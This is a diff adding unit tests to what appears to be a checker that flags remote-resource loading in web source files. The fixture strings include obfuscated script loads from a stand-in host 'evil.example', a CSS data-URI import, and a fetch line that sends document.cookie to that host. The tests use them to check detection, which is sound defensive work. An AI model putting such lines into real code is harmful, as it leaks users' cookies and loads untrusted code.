@@ -2828,5 +2828,56 @@ class OfflinePromise(unittest.TestCase):
                    "a { background: url(https://example.com/a.png) }\n", "absolute-url example.com")
         self.flags("src/a.css", "a { background: URL(https://example.com/a.png) }\n", "absolute-url example.com")
 
+    # --- Codex on #33 (058dca3) -------------------------------------------------------------------
+
+    def test_parenthesised_plain_attribute_stays_relative(self):
+        # Codex on #33 (058dca3): inside an ordinary quoted attribute "(" is text, so
+        # href="(https://example.com)" is a relative path. Grouping only counts between two quotes
+        # (a binding's JS) or before the quote.
+        self.assertEqual(self.clean("src/i.html", '<a href="(https://example.com)">local</a>\n'), 1)
+        (self.repo / "src/i.html").unlink()
+        for source in ['<img :src="(\'https://example.com/a.png\')">', '<img src={(\'https://example.com/a.png\')} />',
+                       '<a href="https://example.com">x</a>']:
+            with self.subTest(source=source):
+                (self.repo / "src/i.vue").unlink(missing_ok=True)
+                self.flags("src/i.vue", source + "\n", "absolute-url example.com")
+        (self.repo / "src/i.vue").unlink()
+
+    def test_css_escaped_quote_inside_data_stylesheet(self):
+        # Codex on #33 (058dca3): \" inside a CSS string is part of the value, not its end.
+        self.flags("src/a.css", '@import url("d\\61 ta:text/css,@import%20\\"https%3A%2F%2Fevil.example/x.css\\"");\n',
+                   "evil.example")
+        (self.repo / "src/a.css").unlink()
+        # Clean decoy: an escaped quote inside an ordinary local value.
+        self.assertEqual(self.clean("src/a.css", 'a::after { content: "say \\"hi\\""; background: url("img/a.png") }\n'), 1)
+
+    def test_js_escaped_resource_url_fails(self):
+        # Codex security review on #33 (058dca3): JS decodes \x68 before the URL is loaded.
+        for source in ["s.src='\\x68ttps://evil.example/payload.js'; document.head.append(s);\n",
+                       "s.src = \"\\u0068ttps://evil.example/p.js\";\n",
+                       "s.setAttribute('src', 'https\\x3a//evil.example/p.js');\n"]:
+            with self.subTest(source=source):
+                (self.repo / "src/a.js").unlink(missing_ok=True)
+                self.flags("src/a.js", source, "evil.example")
+        (self.repo / "src/a.js").unlink()
+        # Clean decoys: escapes in ordinary strings, and an escaped relative path.
+        self.assertEqual(self.clean("src/a.js", "const m = 'line\\nnext \\x41';\ns.src = './img\\x2fa.png';\n"), 1)
+
+    def test_standalone_classic_script_this_fetch_fails(self):
+        # Codex security review on #33 (058dca3): a .js file may be loaded as a classic script,
+        # where top-level this is the global object.
+        self.flags("src/a.js", "this.fetch('https://evil.example/leak?d=' + document.cookie);\n", "fetch")
+        (self.repo / "src/a.js").unlink()
+        # Clean decoys: a module (import/export), CommonJS, an .mjs file, and this inside a function.
+        for rel, source in [("src/a.js", "import x from './x.js';\nthis.fetch(u);\n"),
+                            ("src/a.js", "export const a = 1;\nthis.fetch(u);\n"),
+                            ("src/a.js", "const x = require('./x');\nthis.fetch(u);\nmodule.exports = x;\n"),
+                            ("src/a.mjs", "this.fetch(u);\n"),
+                            ("src/a.js", "function f(){ return this.fetch(u); }\n")]:
+            with self.subTest(rel=rel, source=source):
+                for old in (self.repo / "src").iterdir():
+                    old.unlink()
+                self.assertEqual(self.clean(rel, source), 1)
+
 if __name__ == "__main__":
     unittest.main()
